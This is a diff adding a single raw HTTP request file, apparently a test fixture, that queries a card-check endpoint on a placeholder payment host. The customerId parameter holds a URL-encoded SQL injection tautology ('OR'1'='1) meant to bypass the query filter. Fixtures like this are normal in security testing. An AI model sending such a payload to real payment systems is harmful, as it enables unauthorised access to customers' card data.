@@ -1,0 +1,5 @@
+GET /cards/check?customerId=x%27OR%271%27%3D%271 HTTP/1.1
+Host: pay.example.com
+Accept: application/json
+X-Request-Id: 5d0c1f7e
+
